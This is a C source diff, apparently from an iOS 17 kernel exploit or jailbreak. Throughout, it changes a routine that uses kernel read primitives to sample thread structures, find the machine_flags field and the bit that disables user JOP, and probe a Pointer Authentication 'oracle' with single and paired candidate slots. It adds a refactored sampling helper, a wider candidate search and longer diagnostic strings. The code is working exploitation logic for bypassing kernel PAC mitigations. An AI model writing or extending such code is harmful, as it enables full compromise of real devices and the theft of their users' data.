@@ -906,6 +906,33 @@ static bool rc_rank_cand_higher(const RcFlagsCand *a, const RcFlagsCand *b)
     return a->off < b->off;
 }
 
+static void rc_sample_flag_mask(const uint64_t *sampledTargets, int nSampled,
+                                uint32_t off, uint32_t sw1, uint32_t sw2, uint32_t mask,
+                                bool *outKaddr, int *outZeroMask, int *outZeroExact)
+{
+    bool sampleKaddr = false;
+    int zMask = 0;
+    int eMask = 0;
+    for (int ti = 0; ti < nSampled; ti++) {
+        uint64_t tAddr = sampledTargets[ti];
+        if (is_kaddr_valid(kread64(tAddr + (off & ~7ULL)))) {
+            sampleKaddr = true;
+            break;
+        }
+        uint32_t tVal = kread32(tAddr + off);
+        if ((tVal & mask) == 0) {
+            zMask++;
+            if ((tVal & ~mask) == (sw1 & ~mask) ||
+                (tVal & ~mask) == (sw2 & ~mask)) {
+                eMask++;
+            }
+        }
+    }
+    *outKaddr = sampleKaddr;
+    *outZeroMask = zMask;
+    *outZeroExact = eMask;
+}
+
 static bool rc_prepare_ios17_pac_bridge(uint64_t selfThreadAddr, uint64_t selfThreadAddr2, uint64_t targetThreadAddr)
 {
     if (terminus_is_active() || !gIsPACSupported || pac_is_local_active()) {
@@ -966,7 +993,7 @@ static bool rc_prepare_ios17_pac_bridge(uint64_t selfThreadAddr, uint64_t selfTh
     int nCands = 0;
     RcFlagsCand bit0Cands[16];
     int nBit0Cands = 0;
-    RcFlagsCand singleCands[16];
+    RcFlagsCand singleCands[24];
     int nSingleCands = 0;
     int rawBit0Count = 0;
 
@@ -991,23 +1018,9 @@ static bool rc_prepare_ios17_pac_bridge(uint64_t selfThreadAddr, uint64_t selfTh
             bool sampleKaddr = false;
             int zeroExact = 0;
             int zeroBit0 = 0;
-            for (int ti = 0; ti < nSampled; ti++) {
-                uint64_t tAddr = sampledTargets[ti];
-                if (is_kaddr_valid(kread64(tAddr + (off & ~7ULL)))) {
-                    sampleKaddr = true;
-                    break;
-                }
-                uint32_t tVal = kread32(tAddr + off);
-                if ((tVal & ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT) == 0) {
-                    zeroBit0++;
-                    if ((tVal & ~ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT) ==
-                        (sw1 & ~ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT) ||
-                        (tVal & ~ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT) ==
-                        (sw2 & ~ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT)) {
-                        zeroExact++;
-                    }
-                }
-            }
+            rc_sample_flag_mask(sampledTargets, nSampled, off, sw1, sw2,
+                                ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT,
+                                &sampleKaddr, &zeroBit0, &zeroExact);
             if (!sampleKaddr && zeroBit0 > 0) {
                 rawBit0Count++;
                 RcFlagsCand c = {
@@ -1028,29 +1041,27 @@ static bool rc_prepare_ios17_pac_bridge(uint64_t selfThreadAddr, uint64_t selfTh
             }
         }
 
-        if (sw1 != sw2 || sw1 == tw) continue;
+        if (sw1 != sw2) continue;
 
-        uint32_t clearMask = sw1 & ~tw;
-        bool singleBitDiff = (clearMask != 0 && __builtin_popcount(clearMask) == 1 && (sw1 & ~clearMask) == tw);
-        if (singleBitDiff && off >= 0x74U && off < 0x280U) {
-            bool sampleKaddr = false;
-            int zMask = 0;
-            int eMask = 0;
-            for (int ti = 0; ti < nSampled; ti++) {
-                uint64_t tAddr = sampledTargets[ti];
-                if (is_kaddr_valid(kread64(tAddr + (off & ~7ULL)))) {
-                    sampleKaddr = true;
-                    break;
-                }
-                uint32_t tVal = kread32(tAddr + off);
-                if ((tVal & clearMask) == 0) {
-                    zMask++;
-                    if ((tVal & ~clearMask) == (sw1 & ~clearMask)) {
-                        eMask++;
-                    }
-                }
-            }
-            if (!sampleKaddr) {
+        bool loggedSlot = false;
+        if (off >= 0x74U && off < 0x280U && sw1 != 0 && sw1 < 0x10000U) {
+            uint32_t rem = sw1;
+            while (rem != 0) {
+                uint32_t clearMask = rem & (~rem + 1U);
+                rem &= ~clearMask;
+                if (clearMask == 0) break;
+
+                bool matchesTargetDiff = (sw1 != tw && (sw1 & ~clearMask) == tw);
+                bool sampleKaddr = false;
+                int zMask = 0;
+                int eMask = 0;
+                rc_sample_flag_mask(sampledTargets, nSampled, off, sw1, sw2, clearMask,
+                                    &sampleKaddr, &zMask, &eMask);
+                if (sampleKaddr || zMask == 0) continue;
+
+                bool majorityMatch = (zMask * 2 >= nSampled && eMask * 2 >= nSampled);
+                if (!matchesTargetDiff && !majorityMatch) continue;
+
                 RcFlagsCand c = {
                     .off = off,
                     .mask = clearMask,
@@ -1063,12 +1074,19 @@ static bool rc_prepare_ios17_pac_bridge(uint64_t selfThreadAddr, uint64_t selfTh
                     .exactSelfMatch = true,
                     .allTargetMatch = (zMask == nSampled),
                 };
-                if (nSingleCands < 16) singleCands[nSingleCands++] = c;
-                if (!addedBit0 && nCands < 48) cands[nCands++] = c;
+                if (nSingleCands < 24) singleCands[nSingleCands++] = c;
+                if (!(addedBit0 && clearMask == ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT) && nCands < 48) {
+                    cands[nCands++] = c;
+                }
+                if ((matchesTargetDiff || majorityMatch) && !loggedSlot && dPos + 32 < sizeof(diagSummary)) {
+                    int n = snprintf(diagSummary + dPos, sizeof(diagSummary) - dPos,
+                                     "%s0x%x:%x/%x", dPos ? " " : "", off, sw1, tw);
+                    if (n > 0) dPos += (size_t)n;
+                    loggedSlot = true;
+                }
             }
         }
-
-        if (dPos + 32 < sizeof(diagSummary)) {
+        if (sw1 != tw && !loggedSlot && dPos + 32 < sizeof(diagSummary)) {
             int n = snprintf(diagSummary + dPos, sizeof(diagSummary) - dPos,
                              "%s0x%x:%x/%x", dPos ? " " : "", off, sw1, tw);
             if (n > 0) dPos += (size_t)n;
@@ -1104,19 +1122,47 @@ static bool rc_prepare_ios17_pac_bridge(uint64_t selfThreadAddr, uint64_t selfTh
     }
 
     int oracleTries = 0;
-    char probeDiag[96];
+    char probeDiag[180];
+    size_t pPos = 0;
     probeDiag[0] = '\0';
-    for (int i = 0; i < nCands && oracleTries < 8; i++) {
+    for (int i = 0; i < nCands && oracleTries < 10; i++) {
         const RcFlagsCand *c = &cands[i];
         oracleTries++;
         if (pac_probe_ios17_slot_with_mask(c->off, c->mask)) {
-            RC_BRIDGE_DIAG("oracle=0x%x/%x(ex=%d/%d)", c->off, c->mask, c->zeroExact, nSampled);
+            RC_BRIDGE_DIAG("oracle=0x%x/%x(ex=%d/%d,z=%d/%d)",
+                           c->off, c->mask, c->zeroExact, nSampled, c->zeroMask, nSampled);
             RC_DIAG("iOS17 arm64 PAC oracle active off=0x%x mask=0x%x (sw=0x%x ex=%d/%d z=%d)",
                     c->off, c->mask, c->sw1, c->zeroExact, nSampled, c->zeroMask);
             return true;
         }
-        if (i == 0 && pac_last_probe_diag()[0] != '\0') {
-            snprintf(probeDiag, sizeof(probeDiag), " %s", pac_last_probe_diag());
+        if (pPos < 140 && pac_last_probe_diag()[0] != '\0') {
+            int m = snprintf(probeDiag + pPos, sizeof(probeDiag) - pPos,
+                             "%s%s", pPos ? "," : " ", pac_last_probe_diag());
+            if (m > 0) pPos += (size_t)m;
+        }
+    }
+
+    int pairTries = 0;
+    int pairBound = nCands < 6 ? nCands : 6;
+    for (int i = 0; i < pairBound && pairTries < 8; i++) {
+        for (int j = i + 1; j < pairBound && pairTries < 8; j++) {
+            if (cands[i].off == cands[j].off) continue;
+            pairTries++;
+            if (pac_probe_ios17_slot_pair(cands[i].off, cands[i].mask,
+                                          cands[j].off, cands[j].mask)) {
+                RC_BRIDGE_DIAG("oracle=0x%x/%x+0x%x/%x",
+                               cands[i].off, cands[i].mask,
+                               cands[j].off, cands[j].mask);
+                RC_DIAG("iOS17 arm64 PAC oracle pair active 0x%x/%x + 0x%x/%x",
+                        cands[i].off, cands[i].mask,
+                        cands[j].off, cands[j].mask);
+                return true;
+            }
+            if (pairTries == 1 && pPos + 8 < sizeof(probeDiag) && pac_last_probe_diag()[0] != '\0') {
+                int m = snprintf(probeDiag + pPos, sizeof(probeDiag) - pPos,
+                                 "%s%s", pPos ? "," : " ", pac_last_probe_diag());
+                if (m > 0) pPos += (size_t)m;
+            }
         }
     }
 
@@ -1131,8 +1177,9 @@ static bool rc_prepare_ios17_pac_bridge(uint64_t selfThreadAddr, uint64_t selfTh
         if (uniqueBit0 || dominantMajority) {
             off_thread_machine_flags = top->off;
             g_RC_disableJopMask = ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT;
-            RC_BRIDGE_DIAG("bit0=0x%x(sw=0x%x,ex=%d/%d%s)",
-                           off_thread_machine_flags, top->sw1, top->zeroExact, nSampled, probeDiag);
+            RC_BRIDGE_DIAG("bit0=0x%x(sw=0x%x,ex=%d/%d,z=%d/%d%s)",
+                           off_thread_machine_flags, top->sw1, top->zeroExact, nSampled,
+                           top->zeroMask, nSampled, probeDiag);
             RC_DIAG("iOS17 arm64 machine_flags bit0 off=0x%x sw=0x%x ex=%d/%d nxt=0x%x:%d%s [%s]",
                     off_thread_machine_flags, top->sw1, top->zeroExact, nSampled,
                     (nBit0Cands > 1) ? bit0Cands[1].off : 0U, secondExact, probeDiag, diagSummary);
@@ -1151,8 +1198,9 @@ static bool rc_prepare_ios17_pac_bridge(uint64_t selfThreadAddr, uint64_t selfTh
         if (uniqueSingle || majoritySingle) {
             off_thread_machine_flags = top->off;
             g_RC_disableJopMask = top->mask;
-            RC_BRIDGE_DIAG("diff=0x%x/%x(sw=0x%x,ex=%d/%d%s)",
-                           off_thread_machine_flags, g_RC_disableJopMask, top->sw1, top->zeroExact, nSampled, probeDiag);
+            RC_BRIDGE_DIAG("diff=0x%x/%x(sw=0x%x,ex=%d/%d,z=%d/%d%s)",
+                           off_thread_machine_flags, g_RC_disableJopMask, top->sw1,
+                           top->zeroExact, nSampled, top->zeroMask, nSampled, probeDiag);
             RC_DIAG("iOS17 arm64 machine_flags diff off=0x%x mask=0x%x sw=0x%x ex=%d/%d%s [%s]",
                     off_thread_machine_flags, g_RC_disableJopMask, top->sw1, top->zeroExact,
                     nSampled, probeDiag, diagSummary);
